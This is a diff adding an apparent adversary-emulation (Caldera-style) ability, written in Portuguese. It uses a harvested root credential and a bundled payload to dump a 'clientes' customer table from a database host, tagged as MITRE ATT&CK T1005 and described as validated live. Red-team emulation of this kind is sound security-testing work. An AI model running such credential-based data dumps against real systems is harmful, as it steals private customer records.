@@ -1,0 +1,16 @@
+- id: 7c3e1a90-1b2c-4d3e-8f40-000000000008
+  name: BSDCorp - Exfil MySQL tabela clientes
+  description: >
+    mysqltool (pymysql, payload) conecta no banco-de-dados com a cred coletada e faz SELECT *
+    FROM clientes (trofeu). T1005. Validado ao vivo.
+  tactic: collection
+  technique:
+    attack_id: T1005
+    name: Data from Local System
+  platforms:
+    linux:
+      sh:
+        command: |
+          echo '[exfil-db] SELECT * FROM clientes @ banco-de-dados' >&2; python3 mysqltool.pyz banco-de-dados root '#{bsdcorp.db.password}' bsdcorp 'SELECT * FROM clientes'
+        payloads:
+          - mysqltool.pyz
